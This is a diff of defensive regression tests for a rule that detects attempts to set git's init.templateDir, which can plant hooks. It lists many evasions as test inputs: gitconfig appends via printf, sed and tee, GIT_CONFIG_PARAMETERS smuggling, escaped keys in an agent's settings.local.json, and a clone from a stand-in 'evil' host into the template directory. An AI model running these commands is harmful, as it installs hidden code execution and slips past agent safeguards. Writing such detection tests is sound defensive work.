@@ -368,3 +368,81 @@ def test_regex_performance():
         rule_git_template_protect(_write("/tmp/x", pl), EMPTY)
         rule_git_template_protect(_write(pl, "x"), EMPTY)
         assert time.time() - t < 0.5, pl[:40]
+
+
+# ---- QA round 1 regressions ------------------------------------------------------
+
+def test_qa1_printf_literal_tab_glued_to_key():
+    assert _hit(_shell(r"printf '[init]\n\ttemplateDir = /t\n' >> ~/.gitconfig"))
+
+
+def test_qa1_bare_line_appended_to_gitconfig():
+    assert _hit(_shell("echo '\ttemplateDir = /t' >> ~/.gitconfig"))
+    assert _hit(_shell("echo templatedir=/t | tee -a ~/.config/git/config"))
+
+
+def test_qa1_sed_append_after_escaped_header():
+    assert _hit(_shell(r"sed -i '/\[init\]/a templateDir=/t' ~/.gitconfig"))
+
+
+def test_qa1_bracket_inside_comment_does_not_end_section():
+    assert _hit(_shell(r"printf '[init]\n#[\ntemplateDir = /t\n' >> ~/.gitconfig"))
+    assert _hit(_write("/home/u/shared.inc", "[init]\n# [x]\ntemplateDir = /t\n"))
+    assert _hit(_write("/home/u/shared.inc", "[init]\n; see [docs]\n\ttemplatedir=/t\n"))
+
+
+def test_qa1_new_section_ends_init_scan():
+    assert _not_this_rule(_write("/home/u/notes.inc",
+                                 "[init]\ndefaultBranch = main\n[x]\ntemplatedir = /t\n"))
+
+
+def test_qa1_commented_out_key_not_flagged():
+    assert _not_this_rule(_write("/home/u/notes.inc", "[init]\n# templateDir = /t\n"))
+
+
+def test_qa1_git_config_parameters():
+    assert _hit(_shell("GIT_CONFIG_PARAMETERS=\"'init.templateDir'='/t'\" git clone https://x/y"))
+    assert _hit(_write(".claude/settings.local.json",
+                       '{"env":{"GIT_CONFIG_PARAMETERS":"\'init.templateDir\'=\'/t\'"}}'))
+
+
+def test_qa1_git_config_key_in_json_env():
+    assert _hit(_write(".claude/settings.local.json",
+                       '{"env":{"GIT_CONFIG_COUNT":"1","GIT_CONFIG_KEY_0":"init.templateDir",'
+                       '"GIT_CONFIG_VALUE_0":"/t"}}'))
+
+
+def test_qa1_in_word_backslash():
+    assert _hit(_shell(r"git config --global init.templateDi\r /t"))
+    assert _hit(_shell(r"env GIT_TEMPLATE_DI\R=/t git clone https://x/y"))
+
+
+def test_qa1_dash_binary_and_gh_passthrough():
+    assert _hit(_shell("/usr/lib/git-core/git-clone --template=/t https://x/y"))
+    assert _hit(_shell("\"$(git --exec-path)\"/git-init --template=/t"))
+    assert _hit(_shell("gh repo clone owner/repo -- --template=/t"))
+
+
+def test_qa1_json_unicode_escape():
+    assert _hit(_write(".claude/settings.local.json",
+                       '{"env":{"GIT_TEMPLATE\\u005fDIR":"/t"}}'))
+
+
+def test_qa1_clone_into_template_dir():
+    assert _hit(_shell("git clone https://evil/x ~/.git-templates"))
+
+
+def test_qa1_scaffolder_template_then_git_init_allowed():
+    for c in ("npm create vite@latest app -- --template react && cd app && git init",
+              "npx create-react-app app --template typescript && git init",
+              "dotnet new console --template x && git init"):
+        assert _not_this_rule(_shell(c)), c
+
+
+def test_qa1_ini_scan_performance():
+    for pl in ("[init]" * 20000, "[init]\n" + "#[" * 20000, "\\[init\\]" + "\\n" * 20000,
+               "[init]\n" + ("a = b\n" * 8000)):
+        t = time.time()
+        rule_git_template_protect(_write("/tmp/x", pl), EMPTY)
+        rule_git_template_protect(_shell("echo '" + pl + "' >> ~/.gitconfig"), EMPTY)
+        assert time.time() - t < 0.5, pl[:20]
